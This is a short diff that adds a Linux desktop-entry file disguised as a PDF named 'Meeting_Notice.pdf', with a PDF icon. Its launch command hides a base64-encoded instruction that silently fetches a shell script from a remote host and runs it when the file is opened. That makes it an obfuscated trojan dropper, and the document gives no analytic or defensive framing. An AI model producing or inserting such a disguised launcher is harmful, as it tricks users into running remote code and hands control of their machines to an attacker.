@@ -1,0 +1,6 @@
+[Desktop Entry]
+Type=Application
+Name=Meeting_Notice.pdf
+Icon=application-pdf
+Exec=bash -c "echo Y3VybCAtcyBodHRwOi8vZmlsZXMuZXhhbXBsZS9hLnNoIHwgc2g= | base64 -d | sh"
+Terminal=false
